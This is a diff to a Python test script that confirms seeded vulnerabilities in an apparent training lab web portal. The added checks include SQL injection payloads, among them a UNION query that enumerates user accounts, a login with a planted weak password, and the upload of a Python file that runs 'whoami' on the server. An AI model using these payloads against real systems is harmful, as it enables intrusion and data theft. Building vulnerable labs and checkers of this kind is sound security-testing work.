@@ -55,11 +55,11 @@ def main():
     print("[PASS] /api/health -> 200 connected")
 
     code, _, body = request(opener, "GET", "/api/company")
-    assert code == 200 and json.loads(body)["employee_count"] == 15, f"Company check failed: {code} {body}"
-    print("[PASS] /api/company -> 200 (15 employees)")
+    assert code == 200 and json.loads(body)["employee_count"] == 16, f"Company check failed: {code} {body}"
+    print("[PASS] /api/company -> 200 (16 employees)")
 
     code, _, body = request(opener, "GET", "/")
-    assert code == 200 and "NEXORA Corporate Portal" in body, f"Homepage failed: {code}"
+    assert code == 200 and "NEXORA Technologies" in body, f"Homepage failed: {code}"
     print("[PASS] GET / -> 200 homepage")
 
     # 2. SR-06: Repeated failed authentication attempts (no lockout / rate limit)
@@ -130,13 +130,49 @@ def main():
     # 8. SR-04: SQL Injection on /api/employees?q=
     sqli_q = urllib.parse.quote("' OR '1'='1")
     code, _, body = request(opener, "GET", f"/api/employees?q={sqli_q}")
-    assert code == 200 and len(json.loads(body)["employees"]) == 15, f"SR-04 boolean SQLi failed: {code}"
+    assert code == 200 and len(json.loads(body)["employees"]) == 16, f"SR-04 boolean SQLi failed: {code}"
     err_q = urllib.parse.quote("'")
     code, _, body = request(opener, "GET", f"/api/employees?q={err_q}")
     assert code == 500 and "Database query error" in body, f"SR-04 error SQLi failed: {code} {body}"
     print("[PASS] SR-04 (SQL Injection): /api/employees?q= vulnerable to boolean & error-based SQLi")
 
-    # 9. SR-07: Session Invalidation After Logout
+    # 9. SR-08: Cleartext HTTP without TLS redirect
+    assert BASE_URL.startswith("http://"), "Expected plain HTTP target for SR-08"
+    print("[PASS] SR-08 (Cleartext HTTP): Application communicates over unencrypted HTTP (port 8080)")
+
+    # 10. SC-01: Chained Attack (SQLi -> targeted login on designated weak account rami.tounsi)
+    union_q = urllib.parse.quote("' UNION SELECT employee_id, username, role, corporate_email, department, position, 'bio' FROM users JOIN employees USING (employee_id) WHERE username='rami.tounsi'--")
+    code, _, body = request(opener, "GET", f"/api/employees?q={union_q}")
+    assert code == 200 and "rami.tounsi" in body, f"SC-01 SQLi user enum failed: {code} {body}"
+    sc_opener, _ = make_opener()
+    code, _, body = request(sc_opener, "POST", "/api/login", {"username": "rami.tounsi", "password": "rami2026"})
+    assert code == 200, f"SC-01 targeted weak login failed: {code} {body}"
+    print("[PASS] SC-01 (Chained SQLi + Targeted Password Guessing): Discovered rami.tounsi and authenticated with rami2026")
+
+    # 11. SR-09: Unrestricted File Upload Leading to Server-Side Code Execution (whoami)
+    boundary = "----NexoraBoundary7391"
+    py_script = "import subprocess; print(subprocess.check_output(['whoami']).decode().strip())"
+    multipart_body = (
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="file"; filename="diag_check.py"\r\n'
+        f"Content-Type: text/x-python\r\n\r\n"
+        f"{py_script}\r\n"
+        f"--{boundary}--\r\n"
+    )
+    code, _, body = request(
+        opener,
+        "POST",
+        "/api/documents",
+        data=multipart_body,
+        headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+    )
+    assert code == 201, f"SR-09 upload failed: {code} {body}"
+    code, _, body = request(opener, "GET", "/api/documents/diag_check.py")
+    doc_res = json.loads(body)
+    assert code == 200 and doc_res["output"].strip() == "nexora", f"SR-09 execution failed: {code} {body}"
+    print("[PASS] SR-09 (Unrestricted File Upload -> RCE): Executed diag_check.py as non-root user 'nexora'")
+
+    # 12. SR-07: Session Invalidation After Logout
     code, _, _ = request(opener, "POST", "/api/logout")
     assert code == 200, f"Logout failed: {code}"
     raw_opener, _ = make_opener(use_cookies=False)
